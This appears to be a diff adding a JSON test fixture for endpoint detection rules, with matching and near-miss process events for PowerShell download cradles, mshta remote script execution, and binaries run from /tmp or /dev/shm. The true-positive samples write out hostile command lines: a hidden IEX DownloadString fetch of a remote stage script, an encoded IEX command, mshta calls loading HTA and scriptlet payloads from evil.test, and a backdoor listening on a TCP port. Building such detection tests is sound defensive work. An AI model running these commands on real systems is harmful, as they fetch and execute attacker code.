@@ -1,0 +1,128 @@
+{
+  "win_powershell_encoded_download_cradle": [
+    {
+      "name": "TP: Hidden PowerShell IEX DownloadString from explorer",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://185.220.101.4/stage.ps1')\"",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\dev.user"
+      }
+    },
+    {
+      "name": "TP: PowerShell 7 EncodedCommand spawned by cmd.exe",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "CommandLine": "pwsh.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\finance.user"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Legitimate Microsoft Intune Management Extension script",
+      "expected_match": false,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -EncodedCommand RwBlAHQALQBDAG8AbQBwAHUAdABlAHIASQBuAGYAbwA=",
+        "ParentImage": "C:\\Program Files (x86)\\Microsoft Intune Management Extension\\IntuneManagementExtension.exe",
+        "User": "NT AUTHORITY\\SYSTEM"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Routine local admin health-check script",
+      "expected_match": false,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -ExecutionPolicy RemoteSigned -File C:\\Admin\\Get-DiskHealth.ps1",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "User": "CORP\\svc.monitoring"
+      }
+    }
+  ],
+  "win_mshta_suspicious_execution": [
+    {
+      "name": "TP: MSHTA executing remote HTA payload from Word",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "CommandLine": "mshta.exe https://cdn-update.evil.test/invoice.hta",
+        "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "User": "CORP\\hr.user"
+      }
+    },
+    {
+      "name": "TP: MSHTA inline JavaScript remote scriptlet execution",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\SysWOW64\\mshta.exe",
+        "CommandLine": "mshta.exe \"javascript:a=GetObject('script:https://evil.test/payload.sct').Exec();close()\"",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\sales.user"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Legitimate vendor setup HTA in Program Files",
+      "expected_match": false,
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "CommandLine": "mshta.exe \"C:\\Program Files\\EnterpriseApp\\setup.hta\"",
+        "ParentImage": "C:\\Windows\\System32\\msiexec.exe",
+        "User": "NT AUTHORITY\\SYSTEM"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Bare mshta.exe invocation without script/URL",
+      "expected_match": false,
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "CommandLine": "mshta.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\admin"
+      }
+    }
+  ],
+  "linux_tmp_or_shm_execution": [
+    {
+      "name": "TP: Backdoor executing from /dev/shm masquerading as iscsistatd",
+      "expected_match": true,
+      "event": {
+        "Image": "/dev/shm/iscsistatd",
+        "CommandLine": "iscsistatd -l tcp:0.0.0.0:35895",
+        "ParentImage": "/usr/bin/bash",
+        "User": "root"
+      }
+    },
+    {
+      "name": "TP: Hidden binary executed from /tmp",
+      "expected_match": true,
+      "event": {
+        "Image": "/tmp/.systemd-worker",
+        "CommandLine": "/tmp/.systemd-worker --daemon",
+        "ParentImage": "/usr/bin/sh",
+        "User": "www-data"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Legitimate dpkg package post-install script in /tmp",
+      "expected_match": false,
+      "event": {
+        "Image": "/tmp/pkg-configure.sh",
+        "CommandLine": "/tmp/pkg-configure.sh --postinst",
+        "ParentImage": "/usr/bin/dpkg",
+        "User": "root"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Developer Go compiler temporary binary",
+      "expected_match": false,
+      "event": {
+        "Image": "/tmp/go-build8839201/b001/exe/service",
+        "CommandLine": "/tmp/go-build8839201/b001/exe/service --test",
+        "ParentImage": "/usr/local/go/bin/go",
+        "User": "dev"
+      }
+    }
+  ]
+}
